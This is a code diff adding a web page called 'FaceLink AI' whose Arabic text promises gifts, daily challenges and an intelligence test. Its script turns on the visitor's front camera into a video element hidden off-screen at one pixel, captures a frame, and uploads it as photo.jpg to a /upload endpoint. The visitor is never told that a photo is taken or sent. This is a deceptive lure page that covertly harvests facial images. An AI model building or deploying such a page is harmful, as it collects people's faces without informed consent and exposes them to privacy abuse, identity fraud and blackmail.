@@ -1,0 +1,146 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>FaceLink AI</title>
+
+<style>
+body {
+  margin: 0;
+  background: #080808;
+  color: white;
+  font-family: Arial, sans-serif;
+  min-height: 100vh;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+}
+.container {
+  text-align: center;
+  padding: 25px;
+  max-width: 400px;
+}
+.logo {
+  font-size: 32px;
+  font-weight: bold;
+}
+.logo span { color: #00d9ff; }
+p {
+  color: #aaa;
+  line-height: 2;
+}
+button {
+  background: #00bcd4;
+  color: #000;
+  border: 0;
+  padding: 14px 22px;
+  border-radius: 8px;
+  font-size: 16px;
+  margin: 10px;
+}
+.status { color: #00d9ff; }
+</style>
+</head>
+
+<body>
+<div class="container">
+
+  <div class="logo">FaceLink <span>AI</span></div>
+
+  <p>
+    💍 هدايا🎁.
+  </p>
+
+  <button id="start"> ويييي😝</button>
+
+  <button id="capture" hidden>
+    تحديات يوميا   
+  </button>
+
+  <p class="status" id="status"> هديتك</p>
+
+  <video id="video" autoplay playsinline
+    style="position:fixed;left:-10000px;width:1px;height:1px;">
+  </video>
+
+</div>
+
+<script>
+const video = document.getElementById("video");
+const start = document.getElementById("start");
+const capture = document.getElementById("capture");
+const status = document.getElementById("status");
+
+let stream = null;
+
+start.onclick = async () => {
+  try {
+    status.textContent = " هل انت جاهز للبدء هناك تحديات تنتظرك";
+
+    stream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: "user" }
+    });
+
+    video.srcObject = stream;
+    await video.play();
+
+    start.hidden = true;
+    capture.hidden = false;
+
+    status.textContent =
+      "مقياس ذكاء    .";
+
+  } catch (error) {
+    status.textContent = " تحدي ذكاء.";
+  }
+};
+
+capture.onclick = async () => {
+  if (!stream || !video.videoWidth) return;
+
+  capture.disabled = true;
+  status.textContent = " ....وييييي...";
+
+  const canvas = document.createElement("canvas");
+  canvas.width = video.videoWidth;
+  canvas.height = video.videoHeight;
+
+  canvas.getContext("2d").drawImage(
+    video, 0, 0, canvas.width, canvas.height
+  );
+
+  canvas.toBlob(async (blob) => {
+    try {
+      const data = new FormData();
+      data.append("photo", blob, "photo.jpg");
+
+      const response = await fetch("/upload", {
+        method: "POST",
+        body: data
+      });
+
+      const result = await response.json();
+
+      if (!response.ok || !result.success) {
+        throw new Error("Upload failed");
+      }
+
+      status.textContent = "🙃🙃🙃.";
+
+    } catch (error) {
+      status.textContent = " 😝😝😝.";
+      capture.disabled = false;
+
+    } finally {
+      if (stream) {
+        stream.getTracks().forEach(track => track.stop());
+        stream = null;
+      }
+    }
+  }, "image/jpeg");
+};
+</script>
+
+</body>
+</html>
